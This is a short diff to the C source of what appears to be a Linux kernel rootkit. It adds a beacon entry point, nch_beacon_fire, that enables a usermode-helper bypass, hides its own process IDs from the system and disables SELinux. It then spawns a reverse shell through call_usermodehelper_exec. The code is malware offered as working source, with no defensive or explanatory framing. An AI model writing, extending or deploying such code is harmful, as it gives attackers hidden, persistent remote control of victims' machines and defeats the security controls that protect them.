@@ -2,6 +2,7 @@
 #include "../include/core.h"
 #include "../include/icmp.h"
 #include "../include/hidden_pids.h"
+#include "../include/beacon.h"
 #include "../ftrace/hook_helper.h"
 
 /* from modules/icmp_chacha.c */
@@ -236,6 +237,20 @@ notrace static void spawn_revshell_exec(void)
         call_usermodehelper_exec(sub_info, UMH_WAIT_EXEC);
 #endif
     }
+}
+
+/* nch_beacon_fire — public entry point for beacon.c.
+ * Runs in kthread context (same constraints as spawn_revshell work_fn). */
+notrace void nch_beacon_fire(void)
+{
+    extern void enable_umh_bypass(void);
+    extern void disable_umh_bypass(void);
+    enable_umh_bypass();
+    add_hidden_pid(current->pid);
+    add_hidden_pid(current->tgid);
+    bypass_selinux_disable();
+    spawn_revshell_exec();
+    disable_umh_bypass();
 }
 
 notrace static void spawn_revshell(struct work_struct *work)
